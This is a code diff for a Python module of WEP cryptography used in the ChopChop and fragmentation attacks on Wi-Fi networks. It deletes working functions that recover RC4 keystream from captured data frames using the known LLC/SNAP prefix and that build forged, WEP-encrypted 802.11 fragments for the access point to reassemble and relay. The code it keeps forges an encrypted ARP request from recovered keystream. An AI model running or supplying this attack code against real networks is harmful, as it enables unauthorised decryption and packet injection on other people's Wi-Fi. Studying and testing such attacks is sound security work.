@@ -1,13 +1,13 @@
-"""Pure WEP crypto for fragmentation / chopchop (M5/M6).
+"""Pure WEP crypto for ChopChop.
 
 EVERYTHING HERE IS OFFLINE-TESTABLE: no hardware (tests/dot11/test_wep_crypto.py). The
 hardware-in-the-loop part (recognizing the AP's relayed frame) lives in
-fragmentation.py / chopchop.py.
+chopchop.py.
 
 WEP per-frame layout of the encrypted body (after the 24/26-byte MAC header):
     IV(3) | KeyID(1) | RC4( plaintext ++ ICV )      where ICV = CRC32(plaintext)
 The MAC header is cleartext; only plaintext++ICV is RC4'd. Forging needs only the *keystream*
-(the IV's RC4 output), never the key: the whole point of frag/chopchop.
+(the IV's RC4 output), never the key: the whole point of chopchop.
 """
 
 from __future__ import annotations
@@ -16,8 +16,7 @@ import struct
 import zlib
 
 # LLC/SNAP header: the SAME first 6 bytes prefix EVERY 802.11 data frame
-# regardless of protocol, which is the known-plaintext foothold for the
-# fragmentation seed. The 2-byte ethertype follows (IP 0x0800, ARP 0x0806, …).
+# regardless of protocol. The 2-byte ethertype follows (IP 0x0800, ARP 0x0806, …).
 _SNAP_HDR = bytes([0xAA, 0xAA, 0x03, 0x00, 0x00, 0x00])
 _SNAP_ARP = _SNAP_HDR + bytes([0x08, 0x06])
 _ARP_HDR = bytes([0x00, 0x01, 0x08, 0x00, 0x06, 0x04, 0x00, 0x01])  # eth/ip, req
@@ -45,9 +44,7 @@ def arp_request_plaintext(
     *, sender_mac: bytes, sender_ip: bytes, target_ip: bytes
 ) -> bytes:
     """The 36-byte cleartext of a broadcast ARP request (LLC/SNAP ++ ARP), as
-    it sits inside a WEP body before the ICV. Shared by ``forge_arp_request``
-    (encrypt it directly when we have >=40 B keystream) and fragmentation
-    (chop it into ≤16 tiny fragments when we only have an 8-B seed)."""
+    it sits inside a WEP body before the ICV. ``forge_arp_request`` encrypts it."""
     if len(sender_mac) != 6 or len(sender_ip) != 4 or len(target_ip) != 4:
         raise ValueError("sender_mac must be 6 bytes, IPs 4 bytes each")
     return _SNAP_ARP + _ARP_HDR + sender_mac + sender_ip + b"\x00" * 6 + target_ip
@@ -70,86 +67,6 @@ def forge_arp_request(
         sender_mac=sender_mac, sender_ip=sender_ip, target_ip=target_ip
     )
     return wep_encrypt(keystream, plaintext)
-
-
-def seed_keystream_from_data(
-    cipher: bytes, *, want: int = 8, ethertype: int = 0x0800
-) -> bytes:
-    """Recover the first ``want`` bytes of keystream (PRGA) from the leading
-    ciphertext of ANY captured WEP *data* frame: the fragmentation foothold
-    that makes the attack independent of replayable ARPs.
-
-    Every encrypted data frame's plaintext starts with the LLC/SNAP header
-    ``AA AA 03 00 00 00`` (6 bytes, protocol-independent) followed by the 2-byte
-    ethertype. XOR-ing the first ``want`` ciphertext bytes against that known
-    prefix yields keystream tied to the frame's IV. The first 6 bytes are
-    certain; bytes 7-8 are right only if ``ethertype`` matches the frame's
-    (IP 0x0800 is the common case; the daemon also tries ARP 0x0806). ``cipher``
-    is the bytes AFTER the IV+KeyID header (the parser's ``wep_cipher``).
-    """
-    known = _SNAP_HDR + struct.pack(">H", ethertype)   # SNAP ethertype is BE
-    if want < 1 or want > len(known):
-        raise ValueError("seed keystream is at most the 8-byte SNAP+ethertype")
-    if len(cipher) < want:
-        raise ValueError(f"cipher too short: need {want} bytes")
-    return bytes(c ^ p for c, p in zip(cipher[:want], known[:want]))
-
-
-def build_fragments(
-    keystream: bytes,
-    iv: bytes,
-    payload: bytes,
-    *,
-    bssid: bytes,
-    source_mac: bytes,
-    dest_mac: bytes,
-    key_id: int = 0,
-    seq_num: int = 0,
-    max_fragments: int = 16,
-) -> list[bytes]:
-    """Split ``payload`` into ≤``max_fragments`` WEP-encrypted 802.11 fragments,
-    all sharing one ``iv``/``keystream`` (legal: each fragment is its own MPDU
-    with its own ICV; reusing the IV is exactly what makes a short seed useful).
-
-    Each fragment carries up to ``len(keystream) - 4`` plaintext bytes (4 go to
-    the per-fragment ICV). The AP reassembles the decrypted fragments into one
-    MSDU, re-encrypts under a single FRESH IV, and (for a broadcast DA) relays
-    it. That relayed frame is the attack's prize. Headers: ToDS+Protected,
-    More-Fragments set on all but the last, fragment number 0..n-1 in the low
-    nibble of Sequence-Control.
-
-    The 802.11 frame layout (no QoS, 3-address) mirrors arp_replay's builder so
-    the AP accepts it from our associated STA. Returns the fragment frames in
-    order. Pure/offline: verified by a simulated-reassembly round-trip test;
-    the LIVE question (does the AP actually reassemble + relay) is the probe's.
-    """
-    if len(iv) != 3:
-        raise ValueError("iv must be 3 bytes")
-    if len(bssid) != 6 or len(source_mac) != 6 or len(dest_mac) != 6:
-        raise ValueError("bssid/source_mac/dest_mac must be 6 bytes each")
-    cap = len(keystream) - 4
-    if cap < 1:
-        raise ValueError("keystream too short: need >=5 bytes (1 data + 4 ICV)")
-    chunks = [payload[i : i + cap] for i in range(0, len(payload), cap)] or [b""]
-    if len(chunks) > max_fragments:
-        raise ValueError(
-            f"payload needs {len(chunks)} fragments > max {max_fragments} "
-            f"(seed too short: {cap} data bytes/fragment)"
-        )
-    keyid_byte = bytes([(key_id & 0x03) << 6])
-    frames = []
-    for i, chunk in enumerate(chunks):
-        more_frag = 0x04 if i < len(chunks) - 1 else 0x00
-        fc1 = 0x01 | 0x40 | more_frag         # ToDS + Protected (+ MoreFrag)
-        seq_ctl = struct.pack("<H", ((seq_num & 0xFFF) << 4) | (i & 0x0F))
-        header = (
-            b"\x08" + bytes([fc1]) + b"\x00\x00"   # FC + Duration
-            + bssid + source_mac + dest_mac        # Addr1=RA, Addr2=TA, Addr3=DA
-            + seq_ctl
-        )
-        body = iv + keyid_byte + wep_encrypt(keystream, chunk)
-        frames.append(header + body)
-    return frames
 
 
 # The CRC32 residue: crc32(data ++ icv(data)) == this constant for ALL data
